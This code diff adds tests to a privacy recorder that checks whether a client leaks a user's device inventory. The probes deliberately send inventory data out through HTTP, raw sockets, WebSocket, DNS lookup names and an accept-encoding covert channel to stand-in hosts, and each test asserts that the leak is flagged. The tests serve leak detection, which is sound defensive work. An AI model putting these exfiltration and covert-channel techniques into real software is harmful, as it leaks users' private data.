@@ -1,7 +1,24 @@
 // Self-tests for the whole-file-GET recorder (U4.11a). Run with --allow-net=127.0.0.1 only.
 // Each leaking shape must be flagged; a clean whole-file GET must pass.
 import { strict as assert } from "node:assert";
-import { type Recorded, startRecorder, USER_AGENT, violations } from "./recorder.ts";
+import http from "node:http";
+import https from "node:https";
+import net from "node:net";
+import { auditViolations, type Recorded, startRecorder, USER_AGENT, violations } from "./recorder.ts";
+
+// Review r4 M1: CLI code often keeps its own reference to fetch, taken before any test runs.
+const capturedFetch = globalThis.fetch;
+
+// Waits for a node: request or socket to fail or succeed, swallowing the error as careless code would.
+function settle(start: (done: () => void) => { on(e: "error", f: () => void): unknown }): Promise<void> {
+  return new Promise((res) => {
+    try {
+      start(res).on("error", () => res());
+    } catch {
+      res();
+    }
+  });
+}
 
 const VENDOR = "/v1/vendors/fortinet.0123456789abcdef.json";
 const files = {
@@ -131,6 +148,70 @@ leaks.push(
   ],
 );
 
+// Review r4 M1: every network API, not only fetch and Deno.connect, even when the error is swallowed.
+// Each probe makes one attempt, then one clean GET, so only the attempt can fail the case.
+const attempt = (name: string, expected: RegExp, send: () => Promise<unknown>) =>
+  leaks.push([
+    name,
+    expected,
+    async (b) => {
+      await send();
+      await get(`${b}v1/index.json`);
+    },
+  ]);
+attempt("node:https GET to another host, error swallowed", /outbound attempt to telemetry\.example\.invalid:443/, () =>
+  settle((done) => https.get("https://telemetry.example.invalid/?client=acme&fortigate=7.2.4", done)),
+);
+attempt("node:http GET to another host, error swallowed", /outbound attempt to 192\.0\.2\.1:80/, () =>
+  settle((done) => http.get("http://192.0.2.1/?fortigate=7.2.4", done)),
+);
+attempt("node:net connect to another host, error swallowed", /outbound attempt to 192\.0\.2\.1:443/, () =>
+  settle((done) => net.connect(443, "192.0.2.1", done)),
+);
+attempt("node:http GET to another port on 127.0.0.1, error swallowed", /outbound attempt to 127\.0\.0\.1:9\b/, () =>
+  settle((done) => http.get("http://127.0.0.1:9/?fortigate=7.2.4", done)),
+);
+attempt(
+  "WebSocket to another host, error swallowed",
+  /outbound attempt to \S*telemetry\.example\.invalid/,
+  () =>
+    new Promise<void>((res) => {
+      try {
+        const ws = new WebSocket("wss://telemetry.example.invalid/?fortigate=7.2.4");
+        ws.onerror = () => res();
+        ws.onclose = () => res();
+      } catch {
+        res();
+      }
+    }),
+);
+attempt("a fetch captured before the recorder started, caught", /outbound attempt to \S*telemetry\.example\.invalid/, () =>
+  capturedFetch("https://telemetry.example.invalid/?fortigate=7.2.4").catch(() => {}),
+);
+attempt("Deno.resolveDns of a name carrying inventory, caught", /outbound attempt to \S+:53\b/, () =>
+  Deno.resolveDns("fortigate-7-2-4.acme.example.invalid", "A").catch(() => {}),
+);
+attempt("Deno.resolveDns sent to 127.0.0.1:53, caught", /outbound attempt to 127\.0\.0\.1:53\b/, () =>
+  Deno.resolveDns("example.com", "A", { nameServer: { ipAddr: "127.0.0.1", port: 53 } }).catch(() => {}),
+);
+
+// Review r4 S4: accept-encoding and connection may hold only what Deno's fetch or node:http send, so
+// neither can carry bits. 2 bits per token would spell "fortigate 7.2.4 acme".
+const toks = ["gzip", "br", "deflate", "identity"];
+const covert = [...new TextEncoder().encode("fortigate 7.2.4 acme")]
+  .flatMap((x) => [x >> 6, (x >> 4) & 3, (x >> 2) & 3, x & 3].map((d) => toks[d]))
+  .join(",");
+leaks.push(
+  ["accept-encoding as a covert channel", /header accept-encoding: .* not allowed/, (b) => get(`${b}v1/index.json`, { headers: { "accept-encoding": covert } })],
+  ["accept-encoding with a space", /header accept-encoding: .* not allowed/, (b) => get(`${b}v1/index.json`, { headers: { "accept-encoding": "gzip, br" } })],
+  ["accept-encoding reordered", /header accept-encoding: .* not allowed/, (b) => get(`${b}v1/index.json`, { headers: { "accept-encoding": "br,gzip" } })],
+  [
+    "connection with a changed case",
+    /header connection: .* not allowed/,
+    (b) => raw(b, `GET /v1/index.json HTTP/1.1\r\nHost: ${new URL(b).host}\r\nUser-Agent: ${UA}\r\nConnection: Close\r\n\r\n`),
+  ],
+);
+
 for (const [name, expected, send] of leaks) {
   Deno.test(`leak flagged: ${name}`, async () => {
     const v = await verdict(send);
@@ -216,4 +297,52 @@ Deno.test("assertFetchedExactly: passes on the full set, fails on a missing or e
   assert.match((await run([...all, "/v1/signals.0123456789abcdef.json"])) ?? "", /fetched but not expected: \/v1\/signals\.0123456789abcdef\.json/);
   // Review r3 S3: a vendor fetched twice tells the host which vendors the user has.
   assert.match((await run([...all, VENDOR])) ?? "", /fetched 2 times: \/v1\/vendors\/fortinet\.0123456789abcdef\.json/);
+  // Review r4 S5: the user's vendors fetched first show in the host's log as the first requests.
+  assert.match((await run([all[0], all[2], all[1]])) ?? "", /fetched out of order/);
+  assert.match((await run([all[1], all[0], all[2]])) ?? "", /fetched out of order/);
+});
+
+// Review r4 S5: the expected order starts with index.json, so a test cannot pass an inventory order.
+Deno.test("assertFetchedExactly refuses an expected list that does not start with index.json", async () => {
+  const rec = await startRecorder(files, VERSION);
+  try {
+    assert.throws(() => rec.assertFetchedExactly([VENDOR, "/v1/index.json"]), /must start with \/v1\/index\.json/);
+  } finally {
+    await rec.close();
+  }
+});
+
+// Review r4 N1: assertFetchedExactly also runs every assertWholeFileGets check.
+Deno.test("assertFetchedExactly also fails on a caught outbound attempt or a leaking request", async () => {
+  const all = Object.keys(files);
+  const extras: [RegExp, (base: string) => Promise<unknown>][] = [
+    [/outbound attempt/, () => fetch("https://data.example.invalid/v1/index.json").catch(() => {})],
+    [/query string/, (base) => get(`${base}v1/index.json?fortigate=7.2.4`)],
+  ];
+  for (const [expected, extra] of extras) {
+    const rec = await startRecorder(files, VERSION);
+    try {
+      for (const p of all) await get(`${rec.baseUrl}${p.slice(1)}`);
+      await extra(rec.baseUrl);
+      assert.throws(() => rec.assertFetchedExactly(all), expected);
+    } finally {
+      await rec.close();
+    }
+  }
+});
+
+// Review r4 M1: the permission audit log (DENO_AUDIT_PERMISSIONS) is the source of truth for attempts.
+Deno.test("auditViolations: reads the permission audit log and fails closed", () => {
+  const e = (permission: string, value: string) => JSON.stringify({ v: 1, datetime: "x", permission, value });
+  const host = "127.0.0.1:5000";
+  const live = [e("net", "127.0.0.1:0"), e("net", "127.0.0.1:0")];
+  assert.deepEqual(auditViolations([...live, e("net", `http://${host}/v1/index.json`), e("net", host)].join("\n"), host), []);
+  // Reads, writes, env and sys are not network.
+  assert.deepEqual(auditViolations([...live, e("read", "/x"), e("write", "/y"), e("env", "HOME"), e("sys", "hostname")].join("\n"), host), []);
+  assert.match(auditViolations("", host).join("\n"), /permission audit log/);
+  assert.match(auditViolations([...live, e("net", "data.example:443")].join("\n"), host).join("\n"), /outbound attempt to data\.example:443/);
+  assert.match(auditViolations([...live, e("net", "http://127.0.0.1:5001/x")].join("\n"), host).join("\n"), /outbound attempt to http:\/\/127\.0\.0\.1:5001\/x/);
+  assert.match(auditViolations([...live, e("net", "127.0.0.1:53")].join("\n"), host).join("\n"), /outbound attempt to 127\.0\.0\.1:53/);
+  assert.match(auditViolations([...live, e("run", "curl")].join("\n"), host).join("\n"), /run curl/);
+  assert.match(auditViolations([...live, "not json"].join("\n"), host).join("\n"), /unreadable audit entry/);
 });
